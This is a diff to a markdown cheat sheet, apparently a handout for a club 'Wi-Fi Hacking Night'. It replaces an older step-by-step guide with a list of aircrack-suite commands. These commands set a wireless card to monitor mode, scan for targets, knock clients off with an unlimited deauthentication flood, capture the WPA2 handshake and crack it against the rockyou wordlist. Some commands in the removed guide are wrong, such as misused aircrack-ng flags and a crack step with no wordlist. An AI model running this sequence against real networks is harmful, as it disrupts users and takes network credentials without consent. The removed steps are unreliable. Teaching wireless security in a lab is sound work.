@@ -1,56 +1,41 @@
-**Step 1: List all nearby APs**
+# CCSC Wi-Fi Hacking Night - Commands
 
-```bash
-iwlist wlan0 scan
-```
-This command will list all nearby wireless networks (APs) along with their MAC addresses, channel numbers, and
-signal strengths.
+## Verify Interfaces
+`iwconfig`                # List wireless interfaces  
+`iw list wlan0`           # Check adapter capabilities  
 
-**Step 2: Start the monitor mode**
+## Set Interface to Monitor Mode
+`sudo airmon-ng check kill`   # Kill interfering processes  
+`iwconfig`                    # Verify mode  
+`sudo airmon-ng start wlan0`  # Enable monitor mode  
+`iwconfig`                    # Confirm monitor mode  
 
-```bash
-airmon-ng start wlan0
-```
-Replace `wlan0` with your interface name. This command will put your wireless interface into monitor mode.
+## Discover Target Wi-Fi
+`sudo airodump-ng wlan0mon`   # Scan networks  
+# Save: ESSID, BSSID, Channel  
 
-**Step 3: Identify the AP you want to target**
+## Capture 4-Way Handshake
+# Terminal 1 - capture packets  
+`sudo airodump-ng -w capture -c <channel> -d <BSSID> wlan0mon`  
 
-Find the MAC address of the AP you're interested in and note it down.
+# Terminal 2 - deauth clients  
+`sudo aireplay-ng --deauth 0 -a <BSSID> wlan0mon`  
+# Stop with Ctrl+C after handshake is captured  
 
-**Step 4: Start capturing packets**
+## Return to Managed Mode
+`sudo airmon-ng stop wlan0mon`  
+`iwconfig`                  # Verify managed mode  
 
-```bash
-airodump-ng --channel <channel> --bssid <BSSID> mon0
-```
-Replace:
+## Crack WPA2 Password
+# Extract wordlist (if not already extracted)  
+`sudo gzip -d /usr/share/wordlists/rockyou.txt.gz`  
 
-* `<channel>` with the channel number of the AP you want to target (e.g., `6`, `11`, etc.).
-* `<BSSID>` with the MAC address of the AP you noted down in Step 3.
+# Run aircrack-ng against capture file  
+`aircrack-ng -w /usr/share/wordlists/rockyou.txt -b <BSSID> capture-01.cap`  
 
-Example:
-```bash
-airodump-ng --channel 11 --bssid 00:11:22:33:44:55 mon0
-```
-This command will start capturing all traffic on the specified channel and AP.
-
-**Step 5: Capture a handshake**
-
-Wait for a client to connect to the AP. Airodump-ng will automatically detect the handshake and save it to a file
-called `capture.cap`.
-
-**Step 6: Convert the capture file to HCCAPx**
-
-```bash
-aircrack-ng -w capture.cap -J
-```
-This command will generate a new file called `capture.hccapx`.
-
-**Step 7: Crack the handshake**
-
-```bash
-aircrack-ng -w capture.hccapx
-```
-Aircrack-ng will attempt to crack the WPA password using the captured handshake.
-
-Remember to always follow ethical guidelines and obtain proper permission before conducting Wi-Fi penetration
-testing or cracking handshakes.
+## Troubleshooting - Reset Adapter
+`sudo airmon-ng stop wlan0`  
+`sudo ifconfig wlan0 down`  
+`sudo iwconfig wlan0 mode managed`  
+`sudo ifconfig wlan0 up`  
+`systemctl restart NetworkManager`    # Often fixes adapter state
